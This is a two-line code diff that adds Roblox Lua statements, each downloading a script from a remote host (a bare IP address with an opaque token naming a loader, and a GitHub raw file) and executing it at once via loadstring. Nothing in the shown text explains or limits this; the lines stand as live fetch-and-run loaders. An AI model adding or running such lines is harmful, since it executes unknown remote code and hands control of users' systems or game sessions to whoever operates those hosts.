@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("http://72.56.90.233:3910/api/run/eyJpZCI6ImMzOWM4YjcyLTlkNjUtNGQ4Yi1iODNjLWJjOTdlNjc4NzE0MSIsImtpbmQiOiJsb2FkZXIifQ"))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/hubunstoppable2-del/Loading/refs/heads/main/loading"))()
